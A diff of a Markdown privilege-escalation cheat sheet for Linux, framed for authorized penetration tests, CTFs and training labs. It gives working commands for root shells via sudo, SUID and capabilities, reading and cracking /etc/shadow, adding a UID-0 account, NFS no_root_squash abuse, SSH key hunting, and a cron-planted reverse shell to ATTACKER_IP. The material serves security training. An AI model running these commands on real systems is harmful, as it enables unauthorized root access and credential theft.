@@ -1,318 +1,378 @@
-# Linux Enumeration
+# 🐧 Linux Privilege Escalation
 
-> Collect system information to identify potential **Privilege Escalation Vectors**.
+> A structured reference for enumerating and exploiting common Linux privilege escalation vectors, intended for use in authorized penetration testing, CTFs, and security training labs (e.g., HackTheBox, TryHackMe, OSCP prep).
 
 ---
 
-## System Information
+## 📑 Table of Contents
 
-### Hostname
+1. [Linux Enumeration](#-linux-enumeration)
+2. [Kernel Exploits](#-kernel-exploits)
+3. [Sudo Privileges](#-sudo-privileges)
+4. [Exploiting Program Features](#-exploiting-program-features)
+5. [SUID / SGID](#-suid--sgid)
+6. [Linux Capabilities](#-linux-capabilities)
+7. [Cron Jobs](#-cron-jobs)
+8. [PATH Hijacking](#-path-hijacking)
+9. [NFS Privilege Escalation](#-nfs-privilege-escalation)
+10. [SSH Keys & Credentials](#-ssh-keys--credentials)
+11. [References](#-references)
 
+---
+
+## 🔍 Linux Enumeration
+
+Collect system information to identify potential privilege escalation vectors.
+
+### System Information
+
+**Hostname**
 ```bash
 hostname
 ```
+Reveals the target's role on the network.
 
-**Purpose**
-- Display the target hostname (may reveal the server's role).
-
----
-
-### Kernel & OS Information
-
+**Kernel & OS Information**
 ```bash
 uname -a
 cat /proc/version
 cat /etc/issue
 ```
+Identifies the distribution and kernel version — useful for matching known kernel exploits.
 
-**Purpose**
-- Identify the Linux distribution and kernel version.
-- Search for potential Kernel Exploits.
+### User Enumeration
 
----
-
-## User Enumeration
-
-### Current User & Groups
-
+**Current User & Groups**
 ```bash
 id
 ```
+Check for privileged group memberships: `sudo`, `docker`, `lxd`, `adm`, `disk`.
 
-**Purpose**
-- Display the current user and group memberships.
-- Look for privileged groups (e.g., `sudo`, `docker`, `lxd`, `adm`, `disk`).
-
----
-
-### Sudo Privileges
-
+**Sudo Privileges**
 ```bash
 sudo -l
 ```
+Lists commands executable with elevated privileges.
 
-**Purpose**
-- List commands that can be executed with `sudo`.
-
----
-
-### Environment Variables
-
+**Environment Variables**
 ```bash
 env
 ```
+Inspect `PATH` for potential PATH hijacking opportunities.
 
-**Focus On**
-- `PATH` → Check for possible **PATH Hijacking** opportunities.
+### Process Enumeration
 
----
-
-## Process Enumeration
-
-### Running Processes
-
+**Running Processes**
 ```bash
 ps aux
 ```
+Look for services running as root or processes leaking credentials.
 
-**Purpose**
-- Identify services running as **root**.
-- Look for unusual processes or exposed credentials.
-
----
-
-### Command History
-
+**Command History**
 ```bash
 history
 ```
+Search for passwords, tokens, SSH commands, or sensitive admin operations.
 
-**Purpose**
-- Search for passwords, tokens, SSH commands, or sensitive administrative commands.
-
----
-
-## Automated Enumeration (LinPEAS)
-
-### Run LinPEAS
+### Automated Enumeration — LinPEAS
 
 ```bash
 chmod +x linpeas.sh
 ./linpeas.sh
 ```
 
-### Filter Important Results
-
+Filter for high-value findings:
 ```bash
 ./linpeas.sh | grep -Ei "sudo|SUID|Capabilities|Cron|Writable|Password|SSH|Docker|LXD|Kernel|NFS"
 ```
 
-**Focus On**
-- Sudo privileges
-- SUID binaries
-- Linux Capabilities
-- Cron Jobs
-- Writable files/directories
-- Passwords & Credentials
-- SSH Keys
-- Docker / LXD
-- Kernel Version
-- NFS Shares
+**Focus areas:** sudo rights, SUID binaries, capabilities, cron jobs, writable files/dirs, credentials, SSH keys, Docker/LXD, kernel version, NFS shares.
+
+### Useful `find` Commands
+
+| Target | Command |
+|---|---|
+| SUID files | `find / -perm -u=s -type f 2>/dev/null` |
+| Writable directories | `find / -writable -type d 2>/dev/null` |
+| Writable files | `find / -writable -type f 2>/dev/null` |
+| Capabilities | `getcap -r / 2>/dev/null` |
+| Config files | `find / -name "*.conf" 2>/dev/null` |
+| Backup files | `find / -name "*.bak" 2>/dev/null` |
+| Log files | `find / -name "*.log" 2>/dev/null` |
 
 ---
 
-## Useful `find` Commands
+## 💥 Kernel Exploits
 
-### SUID Files
+**Idea:** exploit a known vulnerability in the running kernel version to escalate to root.
+
+**Methodology**
+
+1. **Identify kernel version**
+   ```bash
+   uname -a
+   ```
+2. **Search for matching exploits**
+   ```bash
+   searchsploit <kernel version>
+   ```
+   Also check Google, Exploit-DB, and Linux Exploit Suggester.
+3. **Run the exploit**
+   ```bash
+   ./exploit
+   ```
+   Result: root shell.
+
+> ⚠️ **Notes:** Confirm the exploit precisely matches the kernel/distro before running it — kernel exploits can crash or corrupt the target system. Understand what the exploit does before executing it.
+
+---
+
+## 🔑 Sudo Privileges
+
+**Check sudo permissions**
+```bash
+sudo -l
+```
+Identifies binaries the current user can run as root — these may be abusable for privilege escalation.
+
+**GTFOBins** → [https://gtfobins.github.io/](https://gtfobins.github.io/)
+Cross-reference allowed sudo binaries against GTFOBins for known escalation techniques.
+
+---
+
+## 🛠 Exploiting Program Features
+
+Some binaries have no direct CVE but expose built-in features (shell-out, file read/write, config loading) that can be abused.
+
+**Common candidates:** `vim`, `find`, `tar`, `zip`, `apache2`
+
+**Idea:** look for options that let the program execute commands, read sensitive files, write files, or load arbitrary configs.
+
+### Examples
+
+**Vim**
+```bash
+sudo vim -c ':!/bin/sh'
+```
+→ Root shell.
+
+**Find**
+```bash
+sudo find . -exec /bin/sh \; -quit
+```
+→ Root shell.
+
+**Apache2**
+```bash
+sudo apache2 -f /etc/shadow
+```
+→ Abuses the `-f` config flag to read a sensitive file.
+
+---
+
+## 🧩 SUID / SGID
+
+**Idea:** a SUID-enabled binary runs with the privileges of its *owner*, not the invoking user. If a root-owned binary has the SUID bit set, it may be abused for privilege escalation.
+
+### Enumeration
 
 ```bash
-find / -perm -u=s -type f 2>/dev/null
+find / -type f -perm -04000 -ls 2>/dev/null
 ```
 
-Search for SUID binaries.
+Look for:
+- Root-owned binaries
+- Known exploitable binaries (cross-check with GTFOBins)
 
----
+Reference: [https://gtfobins.github.io/](https://gtfobins.github.io/)
 
-### Writable Directories
+### Exploitation
 
+If `vim` has the SUID bit set:
 ```bash
-find / -writable -type d 2>/dev/null
+vim -c ':!/bin/sh'
 ```
+→ Root shell.
 
-Search for writable directories.
+### Reading `/etc/shadow`
 
----
-
-### Writable Files
-
+If the file is readable:
 ```bash
-find / -writable -type f 2>/dev/null
+unshadow passwd shadow > hashes.txt
+john hashes.txt
 ```
 
-Search for writable files.
+### Adding a Root User
+
+If `/etc/passwd` is writable, append a UID-0 entry:
+```
+attacker:$hash:0:0::/root:/bin/bash
+```
+Then switch to it:
+```bash
+su attacker
+```
+→ Root privileges.
 
 ---
 
-### Linux Capabilities
+## 🧬 Linux Capabilities
+
+**Idea:** capabilities grant a binary specific root-like privileges without full root ownership. A misconfigured capability can still lead to full compromise.
+
+### Enumeration
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-List files with Linux Capabilities.
+Key capabilities to watch for:
+- `cap_setuid`
+- `cap_dac_read_search`
+- `cap_sys_admin`
+
+### Exploitation
+
+Check the binary against GTFOBins: [https://gtfobins.github.io/](https://gtfobins.github.io/)
+
+Example — Python with `cap_setuid+ep`:
+```bash
+python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+```
+→ Root shell.
 
 ---
 
-### Interesting Files
+## ⏱ Cron Jobs
+
+**Idea:** cron jobs run automatically, often as root. If a root-owned cron job executes a script that is writable by the current user, that script can be modified to run arbitrary code as root.
+
+### Enumeration
 
 ```bash
-find / -name "*.conf" 2>/dev/null
-find / -name "*.bak" 2>/dev/null
-find / -name "*.log" 2>/dev/null
+cat /etc/crontab
+ls -la /etc/cron*
 ```
 
-Search for configuration, backup, and log files that may contain useful information.
+Look for root-owned jobs pointing to writable scripts.
 
-# Kernel Exploits
+### Exploitation
 
-## Idea
+Example — root executes `/usr/local/bin/backup.sh`:
+```bash
+ls -la /usr/local/bin/backup.sh
+```
 
-Exploit a vulnerability in the Linux Kernel version to gain `root` privileges.
+If writable, append a reverse shell payload:
+```bash
+bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1
+```
+
+Start a listener on the attacker machine:
+```bash
+nc -lvnp 4444
+```
+→ Root shell on next cron execution.
+
+### PATH Hijacking via Cron
+
+If a cron job invokes a command without an absolute path (e.g. `backup.sh`), it resolves via `$PATH`. Check:
+```bash
+echo $PATH
+```
+If a writable directory appears in `$PATH`, drop a malicious file with the same name there — cron will execute it with root privileges.
 
 ---
 
-## Methodology
+## 🧭 PATH Hijacking
 
-### 1. Identify Kernel Version
+**Idea:** Linux resolves unqualified command names using the directories listed in `$PATH`. If a privileged script calls a command without specifying its full path, that command can be hijacked.
+
+### Enumeration
 
 ```bash
-uname -a
+echo $PATH
+find / -writable 2>/dev/null
 ```
+
+### Exploitation
+
+Example — a root script calls `thm` without a full path:
+```bash
+echo "/bin/bash" > thm
+chmod +x thm
+export PATH=/tmp:$PATH
+```
+Then trigger the vulnerable program.
+→ Root shell.
 
 ---
 
-### 2. Search For Exploits
+## 🗂 NFS Privilege Escalation
 
-Use:
+**Idea:** an NFS export configured with `no_root_squash` allows a remote user to create files on the share that retain root ownership.
+
+### Enumeration
+
+On the target:
+```bash
+cat /etc/exports
+```
+Look for the `no_root_squash` option.
+
+### Mounting the Share
+
+From the attacking machine:
+```bash
+showmount -e TARGET_IP
+mount -o rw TARGET_IP:/share /mnt
+```
+
+### Exploitation
+
+Build a SUID binary inside the mounted share:
+```bash
+gcc exploit.c -o shell
+chmod +s shell
+```
+
+On the target:
+```bash
+./shell
+```
+→ Root shell.
+
+---
+
+## 🔐 SSH Keys & Credentials
+
+**Idea:** privilege escalation doesn't always require exploiting a binary — leaked credentials or SSH private keys belonging to a privileged user can grant direct access.
+
+### Enumeration
 
 ```bash
-searchsploit <kernel version>
+find / -name id_rsa 2>/dev/null
+grep -Ri "password" /home 2>/dev/null
 ```
 
-Other sources:
+### Exploitation
 
-- Google
-- Exploit-DB
-- Linux Exploit Suggester
-
----
-
-### 3. Run The Exploit
-
-After confirming the exploit matches the target system:
-
+If a private key is found:
 ```bash
-./exploit
+chmod 600 id_rsa
+ssh -i id_rsa user@target
 ```
-
-**Result**
-
-- Gain root privileges.
+→ Access to a higher-privileged account.
 
 ---
 
-## Notes
+## 📚 References
 
-- Make sure the exploit matches the kernel version.
-- Some kernel exploits can crash the system.
-- Understand the exploit before running it.
-
----
-
-# Sudo Privileges
-
-## Check Sudo Permissions
-
-```bash
-sudo -l
-```
-
-**Purpose**
-
-- List commands that can be executed with `sudo`.
-- Identify binaries that can be abused for privilege escalation.
+- [GTFOBins](https://gtfobins.github.io/) — curated list of Unix binaries that can be exploited for privilege escalation
+- [Exploit-DB](https://www.exploit-db.com/)
+- [Linux Exploit Suggester](https://github.com/mzet-/linux-exploit-suggester)
+- [LinPEAS (PEASS-ng)](https://github.com/peass-ng/PEASS-ng)
 
 ---
 
-## GTFOBins
-
-https://gtfobins.github.io/
-
-**Idea**
-
-- Search allowed sudo binaries in GTFOBins to find possible privilege escalation techniques.
-
----
-
-# Exploiting Program Features
-
-Some programs do not have a direct exploit, but their built-in features can be abused for privilege escalation.
-
----
-
-## Examples
-
-- `vim`
-- `find`
-- `tar`
-- `zip`
-- `apache2`
-
----
-
-## Idea
-
-Look for options that allow:
-
-- Execute commands.
-- Read sensitive files.
-- Write files.
-- Load alternative configurations.
-
----
-
-## Execution Examples
-
-### Vim
-
-```bash
-sudo vim -c ':!/bin/sh'
-```
-
-**Result**
-
-- Root shell.
-
----
-
-### Find
-
-```bash
-sudo find . -exec /bin/sh \; -quit
-```
-
-**Result**
-
-- Root shell.
-
----
-
-### Apache2
-
-```bash
-sudo apache2 -f /etc/shadow
-```
-
-**Idea**
-
-- Abuse program options to access sensitive information.
+> ℹ️ **Disclaimer:** This document is intended strictly for use in authorized security assessments, CTF competitions, and educational lab environments. Never apply these techniques against systems you do not own or have explicit written permission to test.
